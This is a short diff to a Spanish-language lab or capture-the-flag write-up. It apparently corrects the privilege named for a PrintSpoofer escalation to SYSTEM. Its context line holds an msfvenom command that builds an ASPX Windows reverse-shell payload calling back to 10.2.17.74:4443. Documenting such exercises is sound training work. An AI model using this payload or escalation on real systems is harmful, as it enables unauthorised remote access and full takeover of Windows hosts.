@@ -65,7 +65,7 @@ msfvenom -f aspx -p windows/shell_reverse_tcp LHOST=10.2.17.74 LPORT=4443 -e x86
 - Activación con navegador.
 
 ## Escalada de Privilegios
-- Uso de **PrintSpoofer** (`SeCreateGlobalPrivilege`):
+- Uso de **PrintSpoofer** (`SeImpersonatePrivilege`):
   - Subida y ejecución del binario `PrintSpoofer.exe`.
   - Obtención de shell como `NT AUTHORITY\SYSTEM`.
 
